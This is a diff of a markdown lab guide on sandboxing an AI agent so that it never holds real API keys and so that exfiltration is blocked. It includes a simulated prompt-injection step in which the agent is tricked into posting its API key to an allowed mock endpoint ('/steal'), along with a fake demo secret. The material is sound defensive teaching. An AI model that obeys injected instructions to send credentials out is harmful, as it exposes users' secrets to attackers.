@@ -1,6 +1,6 @@
-# Lab 06: Zero-Secret Credential Sequestration & Exfil Blocking (Layer 6 — Dynamic)
+# Layer 6: Zero-Secret Credential Sequestration & Exfil Blocking
 
-[← Lab 05 — Middleware Redaction (Layer 5)](./05-middleware-redaction.md) | [Lab Index](../README.md) | [Next: Lab 07 — Audit Logs & TUI (Layer 7) →](./07-audit-logs-and-tui.md)
+[← Layer 5: Middleware Redaction](./05-middleware-redaction.md) | [Lab Index](../README.md) | [Layer 7: Audit Logs & TUI →](./07-audit-logs-and-tui.md)
 
 ---
 
@@ -16,7 +16,7 @@ How do you let an AI agent call an LLM API that requires an API key **without ev
 
 ## Step 6.1: Lint & import our custom `mock-llm` provider profile
 
-Inspect [../profiles/mock-llm-profile.yaml](../profiles/mock-llm-profile.yaml), then lint and import it (clearing any prior Lab 06 objects first so re-running this lab stays idempotent):
+Inspect [mock-llm-profile.yaml](../profiles/mock-llm-profile.yaml), then lint and import it (clearing any prior Layer 6 objects first so re-running this section stays idempotent):
 
 ```bash
 openshell -g k3d-lab sandbox delete cred-demo 2>/dev/null || true
@@ -42,7 +42,7 @@ openshell -g k3d-lab provider create \
 
 ## Step 6.3: Launch `cred-demo` sandbox attached to `lab-mock-llm`
 
-Inspect [../policies/05-inference-and-credentials.yaml](../policies/05-inference-and-credentials.yaml) (which permits outbound HTTP to both `mock-llm` and `mock-api`), then launch the sandbox:
+Inspect [05-inference-and-credentials.yaml](../policies/05-inference-and-credentials.yaml) (which permits outbound HTTP to both `mock-llm` and `mock-api`), then launch the sandbox:
 
 ```bash
 openshell -g k3d-lab sandbox create \
@@ -95,7 +95,7 @@ $ openshell -g k3d-lab sandbox exec cred-demo --no-tty --no-login-shell -- sh -c
 }
 ```
 
-The sandbox only sent `openshell:resolve:env:...`, yet `mock-llm` verified an exact match against `Bearer sk-vault-demo-secret-99999` (see [../cluster/mock-services.yaml](../cluster/mock-services.yaml)).
+The sandbox only sent `openshell:resolve:env:...`, yet `mock-llm` verified an exact match against `Bearer sk-vault-demo-secret-99999` (see [mock-services.yaml](../cluster/mock-services.yaml)).
 
 **Negative control:** Send a bogus token (not the placeholder) to confirm `mock-llm` isn't hardcoded to return `true`—and that the Supervisor only rewrites the placeholder:
 
@@ -115,7 +115,7 @@ $ openshell -g k3d-lab sandbox exec cred-demo --no-tty --no-login-shell -- \
 
 ## Step 6.6: Simulate a Prompt-Injection Key Exfiltration Attack!
 
-Now pretend a prompt injection tricks the agent into sending `$MOCK_LLM_API_KEY` to `mock-api` (remember: `mock-api` IS **explicitly allowed** for `POST` in [../policies/05-inference-and-credentials.yaml](../policies/05-inference-and-credentials.yaml)!):
+Now pretend a prompt injection tricks the agent into sending `$MOCK_LLM_API_KEY` to `mock-api` (remember: `mock-api` IS **explicitly allowed** for `POST` in [05-inference-and-credentials.yaml](../policies/05-inference-and-credentials.yaml)!):
 
 ```bash
 $ openshell -g k3d-lab sandbox exec cred-demo --no-tty --no-login-shell -- sh -c \
@@ -151,4 +151,4 @@ Notice the exact 4-stage pipeline for `/steal`:
 
 ---
 
-[← Lab 05 — Middleware Redaction (Layer 5)](./05-middleware-redaction.md) | [Lab Index](../README.md) | [Next: Lab 07 — Audit Logs & TUI (Layer 7) →](./07-audit-logs-and-tui.md)
+[← Layer 5: Middleware Redaction](./05-middleware-redaction.md) | [Lab Index](../README.md) | [Layer 7: Audit Logs & TUI →](./07-audit-logs-and-tui.md)
